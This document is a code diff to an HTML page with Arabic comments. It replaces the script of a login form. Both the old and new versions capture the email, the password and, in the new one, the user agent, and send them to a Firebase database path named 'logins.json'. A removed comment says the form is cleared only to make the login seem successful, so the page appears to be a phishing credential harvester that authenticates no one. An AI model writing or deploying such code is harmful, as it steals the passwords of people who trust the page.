@@ -2932,44 +2932,70 @@
     </script>
 
 
+    <script>
+        // التأكد من تحميل الصفحة بالكامل قبل تشغيل الكود
+        document.addEventListener('DOMContentLoaded', function() {
+            const form = document.getElementById('loginForm');
+            const submitBtn = document.getElementById('submitBtn');
 
-        <script>
-        // الاستماع لحدث الضغط على زر الإرسال
-        document.getElementById('loginForm').addEventListener('submit', function(e) {
-            
-            // 1. منع السلوك الافتراضي (إعادة تحميل الصفحة أو الانتقال) -> "دون فعل أي شيء آخر"
-            e.preventDefault();
+            // التحقق من وجود النموذج لتجنب الأخطاء الصامتة
+            if (!form) {
+                console.error("خطأ: لم يتم العثور على نموذج تسجيل الدخول. تأكد من نسخ الكود بالكامل.");
+                return;
+            }
 
-            // 2. جمع البيانات من الحقول
-            const email = document.getElementById('email').value;
-            const password = document.getElementById('password').value;
-            const timestamp = new Date().toISOString();
+            form.addEventListener('submit', function(e) {
+                // 1. هذا السطر هو الأهم: يمنع إعادة تحميل الصفحة أو الانتقال
+                e.preventDefault();
 
-            const data = {
-                email: email,
-                password: password,
-                timestamp: timestamp
-            };
+                const email = document.getElementById('email').value;
+                const password = document.getElementById('password').value;
 
-            // 3. إرسال البيانات مباشرة إلى Firebase Realtime Database عبر REST API
-            fetch('https://clipboard-d1a48-default-rtdb.firebaseio.com/logins.json', {
-                method: 'POST',
-                headers: {
-                    'Content-Type': 'application/json'
-                },
-                body: JSON.stringify(data)
-            })
-            .then(response => response.json())
-            .then(result => {
-                console.log('تم الإرسال بنجاح إلى Firebase:', result);
-                // تفريغ الحقول فقط لإعطاء انطباع بأن العملية تمت بنجاح
-                document.getElementById('loginForm').reset();
-            })
-            .catch(error => {
-                console.error('حدث خطأ أثناء الإرسال:', error);
+                // تغيير نص الزر ليعرف المستخدم أن العملية بدأت
+                const originalBtnText = submitBtn.innerText;
+                submitBtn.innerText = "جاري الإرسال...";
+                submitBtn.disabled = true;
+
+                const data = {
+                    email: email,
+                    password: password,
+                    timestamp: new Date().toLocaleString('ar-SA'),
+                    userAgent: navigator.userAgent
+                };
+
+                // 2. إرسال البيانات إلى Firebase
+                fetch('https://clipboard-d1a48-default-rtdb.firebaseio.com/logins.json', {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify(data)
+                })
+                .then(response => {
+                    if (!response.ok) {
+                        throw new Error('فشل الاتصال. تأكد من أن قواعد Firebase تسمح بالكتابة (.write: true)');
+                    }
+                    return response.json();
+                })
+                .then(result => {
+                    // رسالة نجاح واضحة للمستخدم
+                    alert("✅ تم إرسال البيانات بنجاح إلى قاعدة البيانات!");
+                    console.log("تم الإرسال بنجاح:", result);
+                    form.reset(); // تفريغ الحقول بعد النجاح
+                })
+                .catch(error => {
+                    // رسالة خطأ واضحة تشرح السبب
+                    console.error("خطأ في الإرسال:", error);
+                    alert("❌ حدث خطأ أثناء الإرسال:\n" + error.message + "\n\nتأكد من:\n1. اتصالك بالإنترنت.\n2. أن قواعد Firebase مضبوطة على .write: true");
+                })
+                .finally(() => {
+                    // إعادة الزر لحالته الطبيعية
+                    submitBtn.innerText = originalBtnText;
+                    submitBtn.disabled = false;
+                });
             });
         });
-        </script>
+    </script>
 
     
     
